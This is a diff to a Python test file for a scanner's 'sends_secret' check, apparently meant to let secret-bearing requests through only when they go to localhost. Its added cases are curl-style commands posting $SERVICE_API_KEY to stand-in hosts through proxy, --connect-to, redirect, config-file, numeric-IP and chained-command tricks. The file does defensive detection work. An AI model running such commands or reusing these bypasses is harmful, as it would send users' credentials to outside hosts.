@@ -296,7 +296,16 @@ def test_digest_covers_links_and_what_was_not_read(tmp_path: Path, monkeypatch: 
     ("http://localhost.example.invalid/", False), ("http://localhost example.invalid/x", False),
     ("http://localhost $OTHER", False), ("'http://localhost/;' http://example.invalid", False),
     ("http://localhost/; echo http://example.invalid", True),
+    ("http://localhost 2>/dev/null", True), ("-sS -o out.json http://localhost", True), ("--max-time 5 http://localhost", True),
+    ("http://localhost -x example.invalid:80", False), ("--connect-to ::example.invalid: http://localhost", False),
+    ("-L http://localhost", False), ("-K cfg http://localhost", False), ("http://localhost 3232235777", False),
 ])
 def test_only_this_computer_is_let_through(where: str, local: bool) -> None:
     secret = "$SERVICE_API_" + "KEY"
     assert bool(skill_scan.sends_secret(f'{FETCH} -d "k={secret}" {where}')) is not local
+
+
+def test_each_request_on_a_line_is_judged() -> None:
+    body = '-d "k=$SERVICE_API_' + 'KEY"'
+    assert skill_scan.sends_secret(f"{FETCH} {body} http://localhost; {FETCH} {body} {HOST}")
+    assert not skill_scan.sends_secret(f"{FETCH} {body} http://localhost; {FETCH} {body} http://127.0.0.1")
